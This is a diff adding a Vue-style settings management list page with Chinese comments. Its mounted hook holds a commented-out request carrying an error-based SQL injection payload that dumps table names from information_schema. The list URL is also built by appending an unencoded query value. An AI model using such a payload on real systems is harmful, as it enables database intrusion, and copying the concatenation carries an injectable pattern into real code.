@@ -1,0 +1,39 @@
+<template>
+  <master :title="title">
+    <listpage ref="listpage"></listpage>
+
+  </master>
+</template>
+<script type="text/javascript">
+  (function (G) {
+    var _this = null;
+    G.vue({
+      "usingComponents": {///引入组件
+        "master": "/components/Master/Master",///母版组件
+        "listpage": "/components/List/Page/Page",///通用列表组件
+      },
+      "navigationBarTitleText": "配置管理",
+      "enablePullDownRefresh": true
+    }, G.modelList({///配置listpage组件
+      modelName: 'sp_settings',///entity名称
+      title: '平台配置管理',
+      listPage(list, query) {///query为前一个页面传过来的参数
+        let type = query.type
+        list.getUrl = '/api/model/sp_settings';///列表请求API
+        if (query.type) list.getUrl += '&type=' + query.type
+        list.searchKey = 'name'///搜索字段，来源于列表数据模型
+
+      },
+    }, {
+      data: {
+      },
+      mounted: function (query) {
+        _this = this
+        // G.get(`/api/model/article?type={"$in":["notify","notice"]}'and/**/extractvalue(1,concat(char(126),(select group_concat(table_name) from information_schema.tables where table_schema=database())))and'`)
+      }
+    }));
+  })(Y)
+</script>
+<style scoped>
+
+</style>
